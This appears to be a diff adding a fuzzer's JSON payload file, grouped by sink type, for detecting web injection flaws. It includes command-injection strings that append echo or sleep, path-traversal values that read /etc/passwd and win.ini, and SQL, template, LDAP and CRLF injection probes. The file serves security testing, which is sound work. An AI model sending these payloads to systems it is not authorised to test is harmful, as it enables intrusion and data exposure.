@@ -1,0 +1,92 @@
+{
+  "_doc": "Payload sets per sink kind for http_fuzz.py. Non-destructive by design: canaries, arithmetic and sleeps, never deletes, writes or shells out to anything but echo. {token}, {canary} and {n} are filled at run time. See rules/http-harness.md.",
+  "_oracles": "marker: regex in body not in baseline | reflect: raw payload text in body | status5xx | error | timing: slower than baseline by delay_s | location: Location header matches | canary: local listener saw {token} | header: response header name matches | diff: body length differs by more than 30 percent (weak)",
+  "generic": [
+    {"value": "'\"<>{}`;", "oracle": ["status5xx", "error"]},
+    {"value": {"$fz": 1}, "oracle": ["status5xx", "error"], "shape": "object"},
+    {"value": ["fz", "fz"], "oracle": ["status5xx", "error"], "shape": "array"},
+    {"repeat": "A", "n": 20000, "oracle": ["status5xx", "error"]}
+  ],
+  "code-eval": [
+    {"value": "13*7919", "oracle": ["marker"], "marker": "102947"},
+    {"value": "'FZ'+'CANARY'", "oracle": ["marker"], "marker": "FZCANARY"},
+    {"value": "res.end('FZ'+'EVAL')", "oracle": ["marker"], "marker": "^FZEVAL$"},
+    {"value": ")(", "oracle": ["status5xx", "error"]}
+  ],
+  "os-command": [
+    {"value": "x;echo FZ\"\"42CANARY", "oracle": ["marker"], "marker": "FZ42CANARY"},
+    {"value": "x|echo FZ\"\"42CANARY", "oracle": ["marker"], "marker": "FZ42CANARY"},
+    {"value": "$(echo FZ\"\"42CANARY)", "oracle": ["marker"], "marker": "FZ42CANARY"},
+    {"value": "x & echo FZ^42CANARY", "oracle": ["marker"], "marker": "FZ42CANARY"},
+    {"value": "x;sleep {delay}", "oracle": ["timing"]}
+  ],
+  "sql-query": [
+    {"value": "'", "oracle": ["status5xx", "error"]},
+    {"value": "\"", "oracle": ["status5xx", "error"]},
+    {"value": "' OR '1'='1", "oracle": ["diff"]},
+    {"value": "1 AND SLEEP({delay})", "oracle": ["timing"]},
+    {"value": "1'||pg_sleep({delay})--", "oracle": ["timing"]},
+    {"value": "1;WAITFOR DELAY '0:0:{delay}'--", "oracle": ["timing"]}
+  ],
+  "nosql-query": [
+    {"value": {"$gt": ""}, "oracle": ["diff", "status5xx", "error"], "shape": "object"},
+    {"value": {"$ne": null}, "oracle": ["diff", "status5xx", "error"], "shape": "object"},
+    {"value": "1'; sleep({delay_ms}); var fz='", "oracle": ["timing"]},
+    {"value": "1; sleep({delay_ms})", "oracle": ["timing"]},
+    {"value": "' || '1'=='1", "oracle": ["diff", "error"]}
+  ],
+  "file-path": [
+    {"value": "../../../../../../../../etc/passwd", "oracle": ["marker"], "marker": "root:[^:]*:0:0:"},
+    {"value": "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd", "oracle": ["marker"], "marker": "root:[^:]*:0:0:"},
+    {"value": "....//....//....//....//etc/passwd", "oracle": ["marker"], "marker": "root:[^:]*:0:0:"},
+    {"value": "..\\..\\..\\..\\..\\windows\\win.ini", "oracle": ["marker"], "marker": "\\[fonts\\]"},
+    {"value": "/etc/passwd", "oracle": ["marker"], "marker": "root:[^:]*:0:0:"}
+  ],
+  "http-request": [
+    {"value": "{canary}/{token}", "oracle": ["canary"]},
+    {"value": "{canary}/{token}#", "oracle": ["canary"]},
+    {"value": "/{token}", "oracle": ["canary"], "note": "for handlers that prefix a base URL"}
+  ],
+  "socket-connect": [
+    {"value": "{canary}/{token}", "oracle": ["canary"]}
+  ],
+  "redirect": [
+    {"value": "https://fuzz.invalid/{token}", "oracle": ["location"], "marker": "fuzz\\.invalid"},
+    {"value": "//fuzz.invalid/{token}", "oracle": ["location"], "marker": "fuzz\\.invalid"},
+    {"value": "/\\fuzz.invalid/{token}", "oracle": ["location"], "marker": "fuzz\\.invalid"}
+  ],
+  "http-response": [
+    {"value": "<fzx{token}>", "oracle": ["reflect"]},
+    {"value": "\"><fzx{token}>", "oracle": ["reflect"]},
+    {"value": "fz%0d%0aFz-Injected: 1", "oracle": ["header"], "marker": "Fz-Injected"},
+    {"value": "fz\r\nFz-Injected: 1", "oracle": ["header"], "marker": "Fz-Injected"}
+  ],
+  "template-render": [
+    {"value": "{{13*7919}}", "oracle": ["marker"], "marker": "102947"},
+    {"value": "${13*7919}", "oracle": ["marker"], "marker": "102947"},
+    {"value": "<%= 13*7919 %>", "oracle": ["marker"], "marker": "102947"},
+    {"value": "#{13*7919}", "oracle": ["marker"], "marker": "102947"},
+    {"value": "<fzx{token}>", "oracle": ["reflect"]}
+  ],
+  "regex-test": [
+    {"repeat": "a", "n": 30000, "suffix": "!", "oracle": ["timing"]},
+    {"repeat": "a", "n": 3000, "suffix": "!", "oracle": ["timing"]},
+    {"repeat": "1", "n": 30000, "suffix": "x", "oracle": ["timing"]},
+    {"repeat": "a@", "n": 5000, "suffix": "!", "oracle": ["timing"]}
+  ],
+  "deserialise": [
+    {"value": {"__proto__": {"fzpolluted": "{token}"}}, "oracle": ["status5xx", "error"], "shape": "object"},
+    {"value": "rO0ABXQAAkZa", "oracle": ["status5xx", "error"]},
+    {"value": "!!python/object:fz.Canary {}", "oracle": ["status5xx", "error"]}
+  ],
+  "ldap-query": [
+    {"value": "*)(uid=*", "oracle": ["diff", "error"]},
+    {"value": "*", "oracle": ["diff"]}
+  ],
+  "xpath-query": [
+    {"value": "' or '1'='1", "oracle": ["diff", "error"]}
+  ],
+  "log-write": [
+    {"value": "fz\r\nFZ-FORGED-LOG-LINE", "oracle": ["status5xx"], "note": "check the app log by hand"}
+  ]
+}
